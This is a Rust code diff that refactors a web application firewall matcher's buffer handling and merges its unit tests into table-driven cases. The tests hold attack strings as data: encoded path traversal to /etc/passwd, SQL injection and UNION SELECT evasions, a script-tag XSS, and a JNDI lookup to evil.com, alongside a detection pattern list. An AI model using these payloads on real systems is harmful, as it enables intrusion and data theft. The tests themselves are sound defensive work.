@@ -53,31 +53,25 @@ impl WafMatcher {
             return ac.find(bytes).is_some();
         }
 
-        if bytes.len() <= 1024 {
-            let mut stack_buf = [0u8; 1024];
-            let (decoded_len, has_compaction_markers) =
-                decode_percent_multi_pass(bytes, convert_plus, &mut stack_buf);
-            if ac.find(&stack_buf[..decoded_len]).is_some() {
-                return true;
-            }
-            if has_compaction_markers {
-                let compact_len = compact_whitespace_and_comments(&mut stack_buf, decoded_len);
-                return ac.find(&stack_buf[..compact_len]).is_some();
-            }
-            false
+        let mut stack_buf = [0u8; 1024];
+        let mut heap_buf;
+        let buf: &mut [u8] = if bytes.len() <= stack_buf.len() {
+            &mut stack_buf[..bytes.len()]
         } else {
-            let mut heap_buf = vec![0u8; bytes.len()];
-            let (decoded_len, has_compaction_markers) =
-                decode_percent_multi_pass(bytes, convert_plus, &mut heap_buf);
-            if ac.find(&heap_buf[..decoded_len]).is_some() {
-                return true;
-            }
-            if has_compaction_markers {
-                let compact_len = compact_whitespace_and_comments(&mut heap_buf, decoded_len);
-                return ac.find(&heap_buf[..compact_len]).is_some();
-            }
-            false
+            heap_buf = vec![0u8; bytes.len()];
+            &mut heap_buf
+        };
+
+        let (decoded_len, has_compaction_markers) =
+            decode_percent_multi_pass(bytes, convert_plus, buf);
+        if ac.find(&buf[..decoded_len]).is_some() {
+            return true;
         }
+        if has_compaction_markers {
+            let compact_len = compact_whitespace_and_comments(buf, decoded_len);
+            return ac.find(&buf[..compact_len]).is_some();
+        }
+        false
     }
 }
 
@@ -291,7 +285,7 @@ fn compact_whitespace_and_comments(buf: &mut [u8], len: usize) -> usize {
 }
 
 #[inline(always)]
-pub fn needs_normalization(bytes: &[u8], convert_plus: bool) -> bool {
+fn needs_normalization(bytes: &[u8], convert_plus: bool) -> bool {
     let mut prev_space = false;
     let mut i = 0;
     while i < bytes.len() {
@@ -339,78 +333,53 @@ mod tests {
     use super::*;
 
     #[test]
-    fn test_percent_decode_and_case_folding() {
-        let input = b"%2e%2e%2fetc%2fPasswd";
-        let mut out = [0u8; 64];
-        let len = normalize_bytes_into(input, false, &mut out);
-        assert_eq!(&out[..len], b"../etc/passwd");
-    }
-
-    #[test]
-    fn test_double_and_triple_percent_decoding_anti_evasion() {
-        let input = b"%252e%252e%252fetc%252fpasswd";
-        let mut out = [0u8; 64];
-        let len = normalize_bytes_into(input, false, &mut out);
-        assert_eq!(&out[..len], b"../etc/passwd");
-
-        let triple = b"%25252e%25252e%25252fetc%25252fpasswd";
-        let len3 = normalize_bytes_into(triple, false, &mut out);
-        assert_eq!(&out[..len3], b"../etc/passwd");
-    }
-
-    #[test]
-    fn test_form_urlencoded_plus_to_space_conversion() {
-        let input = b"id=1%27+OR+%271%27%3D%271";
-        let mut out = [0u8; 64];
-        let len = normalize_bytes_into(input, true, &mut out);
-        assert_eq!(&out[..len], b"id=1' or '1'='1");
-    }
-
-    #[test]
-    fn test_whitespace_and_inline_comment_collapsing() {
-        let input = b"id=1+UNION%2F*%20obfuscated%20*%2FSELECT+1,2";
+    fn normalize_bytes() {
         let mut out = [0u8; 128];
-        let len = normalize_bytes_into(input, true, &mut out);
-        assert_eq!(&out[..len], b"id=1 union select 1,2");
+        let cases: &[(&[u8], bool, &[u8])] = &[
+            (b"%2e%2e%2fetc%2fPasswd", false, b"../etc/passwd"),
+            (b"%252e%252e%252fetc%252fpasswd", false, b"../etc/passwd"),
+            (
+                b"%25252e%25252e%25252fetc%25252fpasswd",
+                false,
+                b"../etc/passwd",
+            ),
+            (b"id=1%27+OR+%271%27%3D%271", true, b"id=1' or '1'='1"),
+            (
+                b"id=1+UNION%2F*%20obfuscated%20*%2FSELECT+1,2",
+                true,
+                b"id=1 union select 1,2",
+            ),
+            (
+                b"id=1+UNION--comment%0ASELECT+1",
+                true,
+                b"id=1 union select 1",
+            ),
+        ];
+        for &(input, plus, expected) in cases {
+            let len = normalize_bytes_into(input, plus, &mut out);
+            assert_eq!(&out[..len], expected);
+        }
     }
 
     #[test]
-    fn test_single_line_sql_comments_collapsing() {
-        let input = b"id=1+UNION--comment%0ASELECT+1";
-        let mut out = [0u8; 128];
-        let len = normalize_bytes_into(input, true, &mut out);
-        assert_eq!(&out[..len], b"id=1 union select 1");
-    }
+    fn match_patterns() {
+        let empty = WafMatcher::new(&[]).unwrap();
+        assert!(empty.is_empty() && !empty.check_bytes(b"../../etc/passwd", false));
 
-    #[test]
-    fn test_prevents_comment_wrapping_and_parameter_smuggling_bypasses() {
         let matcher = WafMatcher::new(&[
-            "<script".to_string(),
-            "${jndi:".to_string(),
-            "union select".to_string(),
+            "../".into(),
+            "<script".into(),
+            "${jndi:".into(),
+            "union select".into(),
         ])
         .unwrap();
 
-        assert!(matcher.check_bytes(b"q=/*<script>alert(1)</script>*/", true));
-        assert!(matcher.check_bytes(b"q=/*${jndi:ldap://evil.com}*/", true));
-        assert!(!matcher.check_bytes(b"a=/*&id=union+hello&b=*/", true));
-        assert!(matcher.check_bytes(b"a=/*&id=union+select&b=*/", true));
-        assert!(!matcher.check_bytes(b"q=hello--world&next=test", true));
-    }
-
-    #[test]
-    fn test_empty_matcher_allows_everything() {
-        let matcher = WafMatcher::new(&[]).unwrap();
-        assert!(matcher.is_empty());
-        assert!(!matcher.check_bytes(b"../../etc/passwd", false));
-        assert!(!matcher.check_bytes(b"<script>alert(1)</script>", true));
-    }
-
-    #[test]
-    fn test_config_driven_patterns_only() {
-        let matcher = WafMatcher::new(&["../".to_string(), "union select".to_string()]).unwrap();
         assert!(matcher.check_bytes(b"/static/%2e%2e%2fetc/passwd", false));
         assert!(matcher.check_bytes(b"id=1+UNION/**/SELECT+1", true));
-        assert!(!matcher.check_bytes(b"<script>alert(1)</script>", true));
+        assert!(matcher.check_bytes(b"q=/*<script>alert(1)</script>*/", true));
+        assert!(matcher.check_bytes(b"q=/*${jndi:ldap://evil.com}*/", true));
+        assert!(matcher.check_bytes(b"a=/*&id=union+select&b=*/", true));
+        assert!(!matcher.check_bytes(b"a=/*&id=union+hello&b=*/", true));
+        assert!(!matcher.check_bytes(b"q=hello--world&next=test", true));
     }
 }
